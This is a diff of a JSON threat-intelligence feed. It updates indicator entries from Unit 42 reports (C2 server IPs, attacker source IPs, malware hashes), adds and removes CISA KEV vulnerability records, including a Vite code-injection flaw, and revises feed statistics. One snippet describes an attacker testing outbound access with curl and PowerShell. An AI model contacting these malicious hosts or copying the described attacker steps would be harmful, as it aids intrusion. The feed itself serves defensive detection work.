@@ -2837,7 +2729,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "2026-12-10 (Thursday): Exploitation of CVE-2026-140097 Delivers Steganographic Rust Shellcode "
     },
     {
@@ -2846,7 +2738,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "ing RCE for host discovery.\n-- Test outbound HTTP access to 167.254.242.39:80 using curl and PowerShell Net.WebClient.\n-"
     },
     {
@@ -2855,7 +2747,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-10-in-the-wild-exploitation-of-CVE-2026-140097.txt",
-      "article_date": "2026-12-11T11:32:09.645994+00:00",
+      "article_date": "2026-12-12T05:15:18.644409+00:00",
       "context": "voc\n- https://github.com/wh0amitz/GodPotato\n\nINDICATORS:\n\n- 185.189.160.75 - Attacker Source IP (GHSA-p4f5-76q4-ffq7 Exp"
     },
     {
@@ -2864,7 +2756,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "sed Mister Shell FastAPI OpenAPI schema)\n\nSHA256 HASHES:\n\n- 9968294eed98a669e0c989e14f7584998ce59e01167aba76ccce1bc145b2"
     },
     {
@@ -2873,7 +2765,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "7ddeb87a60495f291d (nv26.msi - JS/EtherRAT.A MSI dropper)\n- 33e6a15c27348a42cc7fc97d67a866a96a84e8686c363193dc8807801987"
     },
     {
@@ -2882,7 +2774,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "ished user-level persistence and beaconed to a C2 server at 89.124.72.122.\n- Follow-on analysis of the Mister Shell C2 i"
     },
     {
@@ -2891,7 +2783,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": " 6jjrkyXPyeh90gsyqQ5LUc1wMeicLAJk; live as of 2026-12-02)\n- 31.77.14.189 (Mister Shell C2 web panel; port 80; Apache/2.4"
     },
     {
@@ -2900,7 +2792,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "nel; port 80; Apache/2.4.66 Ubuntu; last seen 2026-10-25)\n- 46.149.73.84 (Mister Shell C2 web panel; port 80; Apache/2.4"
     },
     {
@@ -2909,7 +2801,7 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "t build with executeMassPowerShell; last seen 2026-08-25)\n- 2.26.53.194 (Mister Shell C2 web panel; port 80; Apache/2.4."
     },
     {
@@ -2918,56 +2810,22 @@
       "source_name": "Unit 42 (GitHub)",
       "article_title": "2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
       "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-09-Fake-IT-Support-for-Mister-Shell-RAT-and-EtherRAT-Dropper.txt",
-      "article_date": "2026-12-11T11:32:10.259160+00:00",
+      "article_date": "2026-12-12T05:15:19.205278+00:00",
       "context": "he/2.4.58 Ubuntu; earlier UI build; last seen 2026-08-04)\n- 45.61.130.32 (Mister Shell C2 web panel; port 80; Apache/2.4"
-    },
-    {
-      "value": "241803f9a35f79636bc90c652578d39a440a0b82d4d2562717e3ed51c82fdc51",
-      "type": "sha256",
-      "source_name": "Unit 42 (GitHub)",
-      "article_title": "2026-12-08-Farfli-RAT.txt",
-      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-08-Farfli-RAT.txt",
-      "article_date": "2026-12-11T11:32:11.467853+00:00",
-      "context": "\\<C2_IP>).\n\nINDICATORS:\n\nSHA-256 hashes of ZIP archives:\n\n- 241803f9a35f79636bc90c652578d39a440a0b82d4d2562717e3ed51c82f"
-    },
-    {
-      "value": "2bb216d4c5fffd89163f054f5b78d321318bb8622f927e2fbc0c7f3cef6387d7",
-      "type": "sha256",
-      "source_name": "Unit 42 (GitHub)",
-      "article_title": "2026-12-08-Farfli-RAT.txt",
-      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-08-Farfli-RAT.txt",
-      "article_date": "2026-12-11T11:32:11.467853+00:00",
-      "context": "7e3ed51c82fdc51 - Rekap_Mutasi_Akun_20261201 (2)_4700.zip\n- 2bb216d4c5fffd89163f054f5b78d321318bb8622f927e2fbc0c7f3cef63"
-    },
-    {
-      "value": "154.211.92.187",
-      "type": "ip",
-      "source_name": "Unit 42 (GitHub)",
-      "article_title": "2026-12-08-Farfli-RAT.txt",
-      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-08-Farfli-RAT.txt",
-      "article_date": "2026-12-11T11:32:11.467853+00:00",
-      "context": " --> sets UserInitMprLogonScript persistence --> beacons to 154.211.92.187:8083 and 206.238.114.134:8083\n\nTIMELINE (UTC)"
-    },
-    {
-      "value": "206.238.114.134",
-      "type": "ip",
-      "source_name": "Unit 42 (GitHub)",
-      "article_title": "2026-12-08-Farfli-RAT.txt",
-      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-08-Farfli-RAT.txt",
-      "article_date": "2026-12-11T11:32:11.467853+00:00",
-      "context": "onScript persistence --> beacons to 154.211.92.187:8083 and 206.238.114.134:8083\n\nTIMELINE (UTC):\n\n- 2026-11-19: Early w"
-    },
-    {
-      "value": "0af1f8785ef9b6b8b9a8d94101a966c3a688736431a3663b674f24709c270684",
-      "type": "sha256",
-      "source_name": "Unit 42 (GitHub)",
-      "article_title": "2026-12-07-Rust-LLM-Agent-Stealer-with-Telegram-Exfiltration.txt",
-      "article_url": "https://github.com/PaloAltoNetworks/Unit42-timely-threat-intel/blob/main/2026-12-07-Rust-LLM-Agent-Stealer-with-Telegram-Exfiltration.txt",
-      "article_date": "2026-12-11T11:32:12.066471+00:00",
-      "context": "ot just a single fixed call.\n\nINDICATORS:\n\nSHA-256 HASH:\n\n- 0af1f8785ef9b6b8b9a8d94101a966c3a688736431a3663b674f24709c27"
     }
   ],
   "cisa_kev": [
+    {
+      "cve_id": "CVE-2026-140097",
+      "vendor": "Vite",
+      "product": "Vite",
+      "name": "Vite Improper Encoding or Escaping of Output Vulnerability",
+      "description": "Vite contains an improper encoding or escaping of output vulnerability that allows an unauthenticated remote attacker to inject code through crafted module identifiers. Successful exploitation can result in arbitrary code execution.",
+      "date_added": "2026-12-11",
+      "due_date": "2026-12-14",
+      "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
+      "known_ransomware": "Unknown"
+    },
     {
       "cve_id": "CVE-2026-136858",
       "vendor": "JetBrains",
@@ -3506,39 +3364,28 @@
       "due_date": "2026-11-24",
       "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
       "known_ransomware": "Unknown"
-    },
-    {
-      "cve_id": "CVE-2026-111560",
-      "vendor": "Barracuda Networks",
-      "product": "Multiple Products",
-      "name": "Barracuda Networks Multiple Products OS Command Injection Vulnerability",
-      "description": "Barracuda Networks Email Security Gateway (ESG), Load Balancer, Application Delivery Controller (ADC), Message Archiver (BMA), WAF Control Center (WCC), Web Application Firewall (WAF), and Web Security Gateway (WSG) contain an OS command injection vulnerability. This vulnerability could allow an authenticated administrator to inject OS commands that execute with root privileges when the crafted timezone value is subsequently processed. This vulnerability can be chained with CVE-2026-116606",
-      "date_added": "2026-11-10",
-      "due_date": "2026-11-13",
-      "required_action": "Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA’s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA’s “Forensics Triage Requirements” (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.",
-      "known_ransomware": "Unknown"
     }
   ],
   "stats": {
     "total_structured": 205,
-    "total_extracted": 77,
-    "total": 282,
+    "total_extracted": 60,
+    "total": 265,
     "by_type": {
-      "ip": 235,
-      "cve": 23,
-      "sha256": 19,
+      "ip": 229,
+      "sha256": 21,
+      "cve": 10,
       "md5": 5
     },
     "by_source": {
       "Emerging Threats": 100,
       "Binary Defense": 100,
-      "Cisco Talos": 32,
-      "Unit 42 (GitHub)": 21,
-      "Unit 42": 11,
+      "Cisco Talos": 28,
+      "Unit 42 (GitHub)": 20,
       "Microsoft MSTIC": 6,
       "Feodo Tracker": 5,
-      "SANS ISC": 5,
-      "Kaspersky Securelist": 2
+      "Unit 42": 3,
+      "Kaspersky Securelist": 2,
+      "SANS ISC": 1
     }
   },
   "errors": [
@@ -3548,6 +3395,7 @@
     "[c2tracker/Sliver C2]: HTTP Error 404: Not Found",
     "[c2tracker/Metasploit C2]: HTTP Error 404: Not Found",
     "[c2tracker/Brute Ratel C4]: HTTP Error 404: Not Found",
+    "[blog_article/SANS ISC]: The read operation timed out",
     "[blog_rss/Google TAG]: HTTP Error 404: Not Found",
     "[blog_rss/FortiGuard]: HTTP Error 404: Not Found"
   ]
